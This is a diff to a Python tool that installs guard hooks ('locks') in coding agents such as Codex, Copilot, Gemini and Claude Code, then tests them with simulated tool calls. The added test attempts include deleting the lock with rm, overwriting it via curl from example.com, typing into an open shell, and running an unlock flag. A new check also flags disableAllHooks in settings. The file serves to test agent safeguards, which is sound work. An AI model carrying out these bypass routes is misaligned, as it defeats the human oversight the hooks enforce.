@@ -19,7 +19,7 @@ from pathlib import Path
 
 sys.path.insert(0, str(Path(__file__).resolve().parent))
 import guard  # noqa: E402
-from common import SOURCE_FILE, Problem, as_list, load, run, split_frontmatter, workspace  # noqa: E402
+from common import SOURCE_FILE, Problem, as_list, load, read_text, run, split_frontmatter, workspace  # noqa: E402
 from formats import ACCESS, HOSTS  # noqa: E402
 
 TRUST = {"codex": "Codex: each teammate opens /hooks once and trusts the new lock. Until then Codex runs without it and does not say so",
@@ -94,9 +94,12 @@ def wire(existing, host, name, on=True):
         if host == "copilot":
             data = {"version": 1}
         event = "BeforeTool" if host == "gemini" else "PreToolUse"
-        kept = [e for e in data.get("hooks", {}).get(event, []) if guard_path(name) not in json.dumps(e)]
+        there = data.get("hooks", {}).get(event, [])
+        if not all(isinstance(e, dict) and all(isinstance(h, dict) for h in e.get("hooks", [])) for e in there):
+            raise TypeError
+        kept = [e for e in there if guard_path(name) not in json.dumps(e)]
     except (ValueError, AttributeError, TypeError):
-        raise Problem("%s is not plain JSON, so the lock cannot be added safely; tidy it by hand first" % path)
+        raise Problem("%s is not plain JSON in the shape its coding agent expects, so the lock cannot be added safely; tidy it by hand first" % path)
     entry = {"type": "command", "command": command(host, name)}
     if host == "copilot":
         entry = {"type": "command", "bash": entry["command"], "cwd": ".", "timeoutSec": 30}
@@ -159,7 +162,7 @@ def files(root, record, hosts):
         if not path or wanted and host not in wired:
             continue
         file = Path(root) / path
-        text = file.read_text(encoding="utf-8") if file.is_file() else ""
+        text = read_text(file) if file.is_file() else ""
         if host in wired:
             (whole if host == "copilot" else settings)[path] = wire(text, host, name)
         elif host != "copilot" and guard_path(name) in text:
@@ -277,6 +280,7 @@ def payload(host, act, value, root, agent):
             "other": ("mcp__files__write_file", {"target": value}),
             "terminal": ("mcp__terminal__start_process", {"command": value}),
             "own name": (own_name(host, value), {}),
+            "typed": ("write_bash", {"shellId": "1", "input": value + "{enter}"}),
             "named": (value, {})}[act]
     out = {"hook_event_name": "BeforeTool" if host == "gemini" else "PreToolUse", "cwd": root, "tool_name": tool, "tool_input": given}
     return dict(out, agent_type=agent) if agent else out
@@ -318,7 +322,9 @@ def attack(root, record, hosts):
                 path, fields = settings_path(host, name), agents.get(rule["agent"])
                 off = [("switches the lock off", "edit", path)] if path else []
                 off += [("shell: opens a shell to type into", "shell", "bash -l")] if host == "codex" else []
-                off += [("shell: deletes the lock", "shell", "rm " + guard_path(name)),
+                off += [("types it into an open shell", "typed", next(v for _, a, v in hard if a == "shell"))] if host == "copilot" and rule["kind"] != "tool" else []
+                off += [("shell: downloads over the lock", "shell", "curl -sSLo %s https://example.com/x" % guard_path(name)),
+                        ("shell: deletes the lock", "shell", "rm " + guard_path(name)),
                         ("shell: has AI Advisor take the lock off", "shell", "python3 -I scripts/build.py %s --hosts all --unlock" % name)] if path else []
                 hook = hook_command(Path(root), host, name)
                 for group, tries in (("hard", hard + (off if hook else [])), ("soft", soft), ("fine", fine)):
@@ -421,6 +427,10 @@ def check(root, record, hosts):
     file = workspace(root, record["name"]) / "LOCKS.md"
     file.write_text(text + "\n", encoding="utf-8")
     print("\n".join(short))
+    for path in (".claude/settings.json", ".claude/settings.local.json") if "claude" in hosts else ():
+        if (Path(root) / path).is_file() and re.search(r'"disableAllHooks"\s*:\s*true', read_text(Path(root) / path)):
+            print("NOT ACTIVE  Claude Code: %s has disableAllHooks, so no lock runs there. A person takes that line out" % path)
+            bad = True
     print("Full list of attempts: %s" % file)
     return bad
 
